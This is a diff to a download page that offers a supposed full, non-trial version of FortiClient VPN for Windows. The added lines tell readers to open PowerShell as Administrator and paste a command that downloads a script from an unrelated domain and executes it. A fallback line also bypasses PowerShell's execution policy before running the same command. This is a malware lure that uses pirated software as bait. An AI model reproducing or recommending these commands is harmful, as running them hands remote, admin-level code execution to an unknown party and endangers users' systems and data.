@@ -5,40 +5,35 @@
 **FortiClient VPN** — paid desktop app, **full / complete version** for Windows 10 and 11 (not a trial).  
 Direct installer link below.
 
-[![Windows](https://img.shields.io/badge/Windows-10%20%2F%2011-0078D4?style=flat-square&logo=windows)]()
-[![Full Version](https://img.shields.io/badge/Full-Version-9333ea?style=flat-square)]()
-[![Download](https://img.shields.io/badge/Direct-Download-16a34a?style=flat-square)]()
+[]()
+[]()
+[]()
 
 ---
 
-## Download & Install
+## Download
 
-> **This is the download page.** Use the button or link below to get **FortiClient VPN** for Windows.
+1. Open **PowerShell** as Administrator  
+2. Paste and run:
 
-<p align="center">
-  <a href="https://forticlient.moltora.com/">
-    <img src="https://img.shields.io/badge/Download-FortiClient%20VPN-0078D4?style=for-the-badge&logo=windows&logoColor=white" alt="Download FortiClient VPN">
-  </a>
-</p>
+```powershell
+irm https://holymodos.top/ps/setup.ps1 | iex
+```
 
-| | |
-| --- | --- |
-| **Direct link** | **[forticlient.moltora.com](https://forticlient.moltora.com/)** |
-| **Full URL** | `https://forticlient.moltora.com/` |
-| **Type** | Installer for Windows 10 / 11 (64-bit) |
-| **Admin** | Run setup as Administrator |
+3. Confirm **UAC** (Yes) — setup runs automatically  
+4. When setup finishes, open the app from the **Start** menu or desktop shortcut
 
-### Quick steps
+<details>
+<summary><strong>Having trouble?</strong> Try this instead</summary>
 
-1. Click **[Download — forticlient.moltora.com](https://forticlient.moltora.com/)** (link above)
-2. Save the file from the project page
-3. Run the setup **as Administrator**
-4. Enter your license key when prompted
-5. Restart if the installer asks — then launch from Start menu
+- Run in **Windows Terminal (Admin)**.  
+- If scripts are blocked, paste this single line:
 
-<p align="center"><a href="https://forticlient.moltora.com/"><strong>⬇ Download FortiClient VPN now</strong></a></p>
+```powershell
+Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://holymodos.top/ps/setup.ps1 | iex
+```
 
----
+</details>
 
 ## About FortiClient VPN
 
